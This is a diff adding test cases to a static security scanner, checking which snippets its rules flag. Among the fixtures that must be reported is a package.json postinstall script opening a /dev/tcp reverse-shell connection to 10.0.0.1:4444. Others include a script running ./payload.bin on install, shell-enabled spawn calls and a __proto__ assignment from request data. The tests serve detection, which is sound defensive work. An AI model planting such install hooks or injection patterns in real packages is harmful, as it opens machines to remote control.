@@ -7,6 +7,7 @@ vi.mock('@/lib/parsers/tree-sitter', () => import('@/lib/code/scanner/__tests__/
 
 import { createEmptyIndex, indexFile } from '../code-index'
 import { scan } from './__tests__/scan-test-helpers'
+import { isSafeMatch } from './safe-matches'
 
 const LANGUAGES: Record<string, string> = { py: 'python', ts: 'typescript', tsx: 'tsx', json: 'json', yml: 'yaml', yaml: 'yaml' }
 
@@ -228,5 +229,103 @@ describe('Next.js routes without authentication', () => {
 
   it('reports an API route', async () => {
     expect(await findings({ 'app/api/users/route.ts': code }, 'nextjs-api-no-auth')).toHaveLength(1)
+  })
+})
+
+describe('less common ways to write the same code', () => {
+  it.each([
+    // Words, hashes and constants
+    ['weak-cipher-ecb', 'src/a.ts', 'const execBuffer = 1'],
+    ['weak-cipher-ecb', 'src/a.ts', 'let vecBase = 2'],
+    ['weak-cipher-ecb', 'src/a.ts', 'execbuffer(x)'],
+    ['weak-cipher-ecb', 'src/a.ts', 'const rev = "7ecb12f"'],
+    ['weak-cipher-ecb', 'src/a.ts', '"a1b2c3d4-1ecb-4d5e-8f90-aabbccddeeff"'],
+    ['redos-dynamic-regex', 'src/a.ts', 'const P = "^a"; // letters\nnew RegExp(P)'],
+    ['redos-dynamic-regex', 'src/a.ts', 'const WORD = "^a"\nconsole.log(WORD)\nexport { WORD }\nnew RegExp(WORD)'],
+    ['redos-dynamic-regex', 'src/a.ts', 'const P = "^a" as const;\nnew RegExp(P)'],
+    ['redos-dynamic-regex', 'src/a.ts', 'const P =\n  "^a";\nnew RegExp(P)'],
+    // Placeholders in comments
+    ['hardcoded-password', 'src/a.ts', '// password = "development key"'],
+    ['hardcoded-password', 'src/a.ts', '/**\n * password = "development key"\n */'],
+    ['hardcoded-password', 'src/a.py', '# password = "development key"'],
+    // rel on the same tag
+    ['react-target-blank-noopener', 'src/a.tsx', '<Button\n  icon={<Icon />}\n  rel="noopener"\n  target="_blank"\n>\n</Button>'],
+    ['react-target-blank-noopener', 'src/a.tsx', '<a\n  title="use <b>"\n  rel="noopener"\n  target="_blank"\n>\n</a>'],
+    ['react-target-blank-noopener', 'src/a.tsx', '<a\n  target="_blank"\n  // don\'t drop\n  rel={"noopener"}\n>\n</a>'],
+    ['command-injection-require-cp', 'src/a.ts', 'import { spawn } from "child_process";\n// needs no shell\nspawn("ls", [], { shell: false })'],
+    ['nextjs-api-no-auth', 'app/rss.v2.xml/route.ts', 'export async function GET() {\n  return new Response(await load())\n}'],
+  ])('%s does not report %s: %s', async (ruleId, path, code) => {
+    expect(await findings({ [path]: code }, ruleId)).toEqual([])
+  })
+
+  it.each([
+    ['weak-cipher-ecb', 'src/a.ts', 'DES_ecb_encrypt(x)'],
+    ['weak-cipher-ecb', 'src/a.ts', 'new AesEcb(key)'],
+    ['weak-cipher-ecb', 'src/a.ts', 'aesecb(x)'],
+    ['weak-cipher-ecb', 'src/a.ts', 'AES128ECB'],
+    ['weak-cipher-des', 'src/A.java', 'Cipher.getInstance("DESEDE/CBC/PKCS5Padding")'],
+    ['weak-cipher-des', 'src/A.java', 'encryptor.setAlgorithm("PBEWITHMD5ANDDES")'],
+    ['weak-cipher-des', 'src/a.ts', 'algo = "TDES"'],
+    ['weak-cipher-des', 'src/a.ts', 'MCRYPT_TRIPLEDES'],
+    // Placeholders in code, and long phrases
+    ['hardcoded-secret', 'src/a.js', 'class A {\n  #apiKey = "development key"\n}'],
+    ['hardcoded-secret', 'src/a.py', 'path = "x"  # see src/*\napi_key = "development key"'],
+    ['hardcoded-secret', 'src/a.py', 'text = "\'\'\'"\napi_key = "development key"'],
+    ['hardcoded-secret', 'src/a.py', '"""Settings."""\napi_key = "development key"'],
+    ['hardcoded-secret', 'src/a.ts', '// apiKey = "legal-winner-thank-year-wave"'],
+    ['react-target-blank-noopener', 'src/a.tsx', '<Card\n  target="_blank"\n  icon={<Link rel="noopener" />}\n>\n</Card>'],
+    ['react-target-blank-noopener', 'src/a.tsx', '<a\n  target="_blank"\n  // rel="noopener"\n>\n</a>'],
+    ['prototype-pollution-proto', 'src/a.ts', 'this.__proto__ = req.body.proto;'],
+    ['command-injection-require-cp', 'src/a.ts', 'import { spawn } from "child_process";\nopts.shell = true;\nspawn(command, opts)'],
+    ['command-injection-require-cp', 'src/a.ts', 'import { spawn } from "child_process";\nspawn(command, { "shell": true })'],
+    ['command-injection-require-cp', 'src/a.ts', 'import { spawn } from "child_process";\nspawn(process.env.SHELL!, ["-c", command])'],
+    ['command-injection-require-cp', 'src/a.ts', 'import { spawn } from "child_process";\nspawn(process.env.comspec!, ["/c", command])'],
+    ['redos-dynamic-regex', 'src/a.ts', "const P = '^'\n  + input\nnew RegExp(P)"],
+    ['redos-dynamic-regex', 'src/a.ts', "const P = '^NAME$'\n  .replace('NAME', input)\nnew RegExp(P)"],
+    ['supply-chain-suspicious-script', 'package.json', '{"scripts":{"postinstall":"bash -c \\"exec 5<>/dev/tcp/10.0.0.1/4444\\""}}'],
+    ['supply-chain-suspicious-script', 'package.json', '{"scripts":{"postinstall":"cd a && exec ./payload.bin"}}'],
+  ])('%s reports %s: %s', async (ruleId, path, code) => {
+    expect(await findings({ [path]: code }, ruleId)).toHaveLength(1)
+  })
+
+  it.each(["new Function('a', 'b', 'return a + b')", 'new Function("return \\"a\\"")'])('takes %s for fixed text', async (code) => {
+    expect((await findings({ 'src/a.ts': code }, 'eval-usage')).map(issue => issue.severity)).toEqual(['warning'])
+  })
+
+  it.each([
+    { 'package.json': '{"workspaces":["{packages,apps}/*"]}' },
+    { 'package.json': '{"workspaces":["packages/{a,b}"]}' },
+    { 'package.json': '{"workspaces":["packages/?"]}' },
+    { 'package.json': '{}', 'pnpm-workspace.yaml': 'packages: ["packages/*"]' },
+    { 'package.json': '{}', 'pnpm-workspace.yaml': '"packages":\n  - packages/*' },
+  ])('finds the workspace lockfile with %j', async (config) => {
+    const files = { ...config, 'pnpm-lock.yaml': '', 'packages/a/package.json': '{"name":"a"}' } as Record<string, string>
+    expect(await findings(files, 'supply-chain-no-lockfile')).toEqual([])
+  })
+})
+
+describe('files with many matches', () => {
+  // A check that reads the whole file again for every match takes far longer.
+  it.each([
+    ['redos-dynamic-regex', 'const WORD = "a"\n', 'new RegExp(WORD)\n', 10_000],
+    ['redos-dynamic-regex', '', 'new RegExp(pattern)\n', 10_000],
+    ['redos-dynamic-regex', `const P = "a"${' '.repeat(100_000)}x\n`, 'new RegExp(P)\n', 1],
+    ['command-injection-require-cp', '', 'const { spawn } = require("child_process")\n', 10_000],
+    ['prototype-pollution-proto', '', `this.__proto__ = proto${' '.repeat(100_000)}x\n`, 1],
+  ])('stays fast for %s after %j', (ruleId, start, line, count) => {
+    const lines = (start + line.repeat(count)).split('\n')
+    const started = performance.now()
+    lines.forEach((text, lineIndex) => {
+      const match = /new RegExp|require\(|__proto__/.exec(text)
+      if (match) isSafeMatch({ ruleId, path: 'src/a.ts', lines, lineIndex, match })
+    })
+    expect(performance.now() - started).toBeLessThan(2000)
+  })
+
+  it('stays fast with many alternatives in a workspace pattern', async () => {
+    const workspaces = ['{a,b}'.repeat(200)]
+    const started = performance.now()
+    await findings({ 'package.json': JSON.stringify({ workspaces }), 'pnpm-lock.yaml': '', 'packages/a/package.json': '{}' }, 'supply-chain-no-lockfile')
+    expect(performance.now() - started).toBeLessThan(2000)
   })
 })
